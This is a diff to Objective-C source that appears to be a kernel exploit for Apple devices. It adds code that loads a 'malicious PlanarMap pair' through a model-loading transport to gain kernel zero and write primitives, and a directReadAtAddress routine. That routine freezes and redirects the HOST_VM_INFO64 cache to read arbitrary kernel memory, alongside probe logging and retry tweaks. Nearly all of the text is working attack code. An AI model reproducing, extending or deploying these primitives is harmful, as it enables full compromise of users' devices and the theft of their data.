+            @"DIRECT_PRIMITIVE_PROBE control=%@ relay=%@ prime=%lu frozen=%d stable=%d before48=%@ stable48=%@ afterZero48=%@ zero_issued=%d before50=%@ afterMax50=%@ max_issued=%d before58=%@ afterMax58=%@ max2_issued=%d rearm=%d zero_err=%@ max_err=%@ max2_err=%@ rearm_err=%@",
+            Hex64(control), Hex64(relay), (unsigned long)prime.length,
+            freezeLast && freezeCurrent,
+            before && stable && [before isEqualToData:stable],
+            before && before.length > 0x4f ? [NSString stringWithFormat:@"%@",
+                Hex64(Read64(before, 0x48))] : @"n/a",
+            stable && stable.length > 0x4f ? [NSString stringWithFormat:@"%@",
+                Hex64(Read64(stable, 0x48))] : @"n/a",
+            afterZero && afterZero.length > 0x4f ? [NSString stringWithFormat:@"%@",
+                Hex64(Read64(afterZero, 0x48))] : @"n/a",
+            zeroIssued,
+            before && before.length > 0x57 ? [NSString stringWithFormat:@"%@",
+                Hex64(Read64(before, 0x50))] : @"n/a",
+            afterMax && afterMax.length > 0x57 ? [NSString stringWithFormat:@"%@",
+                Hex64(Read64(afterMax, 0x50))] : @"n/a",
+            maxIssued,
+            before && before.length > 0x5f ? [NSString stringWithFormat:@"%@",
+                Hex64(Read64(before, 0x58))] : @"n/a",
+            afterMax2 && afterMax2.length > 0x5f ? [NSString stringWithFormat:@"%@",
+                Hex64(Read64(afterMax2, 0x58))] : @"n/a",
+            max2Issued, rearmCurrent && rearmLast,
+            zeroError.localizedDescription ?: @"none",
+            maxError.localizedDescription ?: @"none",
+            max2Error.localizedDescription ?: @"none",
+            rearmError.localizedDescription ?: @"none"]];
+        self.ready = NO;
+        return [self fail:@"direct primitive probe complete" code:96
                     error:error];
     }
     if ([arguments containsObject:@"--zero-relay-probe"]) {
@@ -2303,8 +2992,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         underlying.unsignedIntValue == 1 && stage.unsignedIntValue == 4;
     if (!expected) {
         return [self fail:[NSString stringWithFormat:
-            @"%@ did not reach the pinned post-store failure: loaded=%d handle=%llu error=%@",
+            @"%@ did not reach the pinned post-store failure: loaded=%d handle=%llu inputs=%u outputs=%u error=%@",
             op, result.loaded, result.programHandle,
+            result.numInputs, result.numOutputs,
             result.errorChain ?: @"missing-result"] code:22 error:error];
     }
     return YES;
@@ -2461,20 +3151,32 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     KRWModelLoadResult *result = [_transport loadModelData:model
         tag:[NSString stringWithFormat:@"zero-%016llx", address] error:error];
     if (!result) return [self fail:@"zero64 transport failure" code:25 error:error];
-    // The native H12 runtime graph is structurally complete, so the parser
-    // returns a live program after processing the malicious PlanarMap pair.
-    // Pin that completion shape as tightly as the legacy post-store reject:
-    // the exact H12 carrier has eight inputs and one output.
+    [self emit:[NSString stringWithFormat:
+        @"zero64 transport loaded=%d exception=%d handle=%llu inputs=%u outputs=%u error=%@",
+        result.loaded, result.exceptionRaised, result.programHandle,
+        result.numInputs, result.numOutputs,
+        result.errorChain ?: @"missing-result"]];
+    // The native H12 and subtype-9 runtime graphs are structurally complete,
+    // so the parser returns a live program after processing the malicious
+    // PlanarMap pair. Pin each completion shape as tightly as the legacy
+    // post-store reject: the exact H12 carrier has eight inputs and one
+    // output; the generated subtype-9 zero carrier has ten inputs and one
+    // output.
     BOOL h12Completed = _profile->hwxCPUSubtype == 3 &&
         _profile->zeroMapCount == 1 && !result.exceptionRaised &&
         result.loaded && result.programHandle != 0 &&
         result.numInputs == 8 && result.numOutputs == 1 && !result.loadError;
-    if (!h12Completed &&
+    BOOL s9Completed = _profile->hwxCPUSubtype == 9 &&
+        _profile->zeroMapCount == 1 && !result.exceptionRaised &&
+        result.loaded && result.programHandle != 0 &&
+        result.numInputs == 10 && result.numOutputs == 1 && !result.loadError;
+    BOOL completedLoad = h12Completed || s9Completed;
+    if (!completedLoad &&
         ![self expectedFailResult:result op:@"zero64" error:error]) return NO;
     if (loadResult) *loadResult = result;
     [self emit:[NSString stringWithFormat:
         @"zero64 issued target=%@ transport=%@ elapsed_ms=%llu",
-        Hex64(address), h12Completed ? @"loaded" : @"post-store-reject",
+        Hex64(address), completedLoad ? @"loaded" : @"post-store-reject",
         ElapsedMilliseconds(operationStart)]];
     return YES;
 }
@@ -2562,14 +3264,19 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     BOOL h18Completed = _profile->zeroMapCount == 2 &&
         !result.exceptionRaised && result.loaded && result.programHandle != 0 &&
         result.numInputs == 7 && result.numOutputs == 1;
-    if (!h18Completed &&
+    BOOL s9Completed = _profile->hwxCPUSubtype == 9 &&
+        _profile->zeroMapCount == 1 && !result.exceptionRaised &&
+        result.loaded && result.programHandle != 0 &&
+        result.numInputs == 7 && result.numOutputs == 1 && !result.loadError;
+    BOOL completedLoad = h18Completed || s9Completed;
+    if (!completedLoad &&
         ![self expectedFailResult:result op:@"write64_max" error:error]) return NO;
     if (loadResult) *loadResult = result;
     if (!_suppressLogging) {
         [self emit:[NSString stringWithFormat:
             @"write64_max issued target=%@ value=%@ transport=%@ elapsed_ms=%llu",
             Hex64(address), Hex64(value),
-            h18Completed ? @"loaded" : @"post-store-reject",
+            completedLoad ? @"loaded" : @"post-store-reject",
             ElapsedMilliseconds(operationStart)]];
     }
     return YES;
@@ -3395,6 +4102,80 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         @"READ_SETUP READY context=%@ aux=%@ target=%@ loads=%lu elapsed_ms=%llu",
         Hex64(f), Hex64(aux), Hex64(address), (unsigned long)totalLoads,
         ElapsedMilliseconds(setupStart)]];
+    return YES;
+}
+
+- (BOOL)directReadAtAddress:(uint64_t)address
+                     output:(void *)output
+                       size:(size_t)size
+                      error:(NSError **)error {
+    if (!output || size == 0 || !address) {
+        if (error) *error = KRWMakeError(31, @"direct read has invalid address or buffer");
+        return NO;
+    }
+    if (!self.ready) {
+        if (error) *error = KRWMakeError(30, @"direct read requested before KRW ready");
+        return NO;
+    }
+    uint64_t control = 0, relay = 0;
+    if (__builtin_add_overflow(_profile->hostVMInfo64ControlBase,
+                               self.slide, &control) ||
+        __builtin_add_overflow(_profile->hostVMInfo64DataBase,
+                               self.slide, &relay)) {
+        if (error) *error = KRWMakeError(31, @"direct read relay address overflow");
+        return NO;
+    }
+    const size_t chunkSize = _profile->hostVMInfo64Size;
+    if (chunkSize == 0 || chunkSize > 0x200) {
+        if (error) *error = KRWMakeError(31, @"direct read invalid relay size");
+        return NO;
+    }
+    [self setSuppressLogging:YES];
+    NSError *localError = nil;
+    BOOL frozen =
+        [self write64MaxAtAddress:control value:UINT64_MAX error:&localError] &&
+        [self write64MaxAtAddress:control + 8 value:0x100 error:&localError];
+    BOOL ok = NO;
+    if (frozen) {
+        ok = YES;
+        for (size_t offset = 0; offset < size; offset += chunkSize) {
+            uint64_t cursor = address + offset;
+            if (cursor < address) {
+                ok = NO;
+                localError = KRWMakeError(31, @"direct read cursor overflow");
+                break;
+            }
+            if (![self bootstrapWrite64AtAddress:control + 0x18
+                                           value:cursor
+                                           error:&localError]) {
+                ok = NO;
+                break;
+            }
+            kern_return_t kr = KERN_FAILURE;
+            mach_msg_type_number_t count = 0;
+            NSData *chunk = HostVMInfo64Copy(1, &kr, &count);
+            if (!chunk || chunk.length != chunkSize || kr != KERN_SUCCESS) {
+                ok = NO;
+                localError = KRWMakeError(31, @"direct host VM info copy failed");
+                break;
+            }
+            size_t remaining = size - offset;
+            size_t copySize = remaining < chunkSize ? remaining : chunkSize;
+            memcpy((uint8_t *)output + offset, chunk.bytes, copySize);
+        }
+        NSError *ignored = nil;
+        [self bootstrapWrite64AtAddress:control + 0x18 value:relay
+                                  error:&ignored];
+        [self zero64AtAddress:control + 8 error:&ignored];
+        [self zero64AtAddress:control error:&ignored];
+    } else {
+        localError = KRWMakeError(31, @"direct read could not freeze HOST_VM_INFO64 cache");
+    }
+    [self setSuppressLogging:NO];
+    if (!ok) {
+        if (error) *error = localError ?: KRWMakeError(31, @"direct read failed");
+        return NO;
+    }
     return YES;
 }
 
@@ -4375,7 +5156,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     uint64_t start = mach_absolute_time();
     uint64_t observed = 0;
     NSUInteger polls = 0;
-    while (ElapsedMilliseconds(start) <= 1500) {
+    while (ElapsedMilliseconds(start) <= 8000) {
         if (_bulkReadValuePollCount >= kBulkReadPollLimit) {
             return [self fail:@"observed write poll limit reached"
                              code:87 error:error];
@@ -4624,15 +5405,31 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     NSMutableData *verification = nil;
     if (operationOK) {
         verification = [NSMutableData dataWithLength:shadowLength];
-        operationOK = [self bulkReadAtAddress:shadowStart
-                                       output:verification.mutableBytes
-                                         size:shadowLength
-                                        error:&operationError] &&
-            [verification isEqualToData:desired];
+        NSString *lastDiff = @"";
+        for (NSUInteger verifyAttempt = 0; verifyAttempt < 4; ++verifyAttempt) {
+            operationOK = [self bulkReadAtAddress:shadowStart
+                                           output:verification.mutableBytes
+                                             size:shadowLength
+                                            error:&operationError] &&
+                [verification isEqualToData:desired];
+            if (operationOK) break;
+            const uint64_t *gotWords = verification.bytes;
+            NSMutableString *diff = [NSMutableString string];
+            for (NSUInteger wi = 0; wi < wordCount; ++wi) {
+                if (gotWords[wi] != desiredWords[wi]) {
+                    [diff appendFormat:@" %lu:%016llx!=%016llx",
+                        (unsigned long)wi, gotWords[wi], desiredWords[wi]];
+                }
+            }
+            lastDiff = diff;
+            usleep(100000);
+            operationError = nil;
+        }
         if (!operationOK && !operationError) {
             operationError = [NSError errorWithDomain:KRWErrorDomain code:89
                 userInfo:@{NSLocalizedDescriptionKey:
-                    @"observed buffer verification mismatch"}];
+                    [NSString stringWithFormat:
+                        @"observed buffer verification mismatch:%@", lastDiff]}];
         }
     }
 
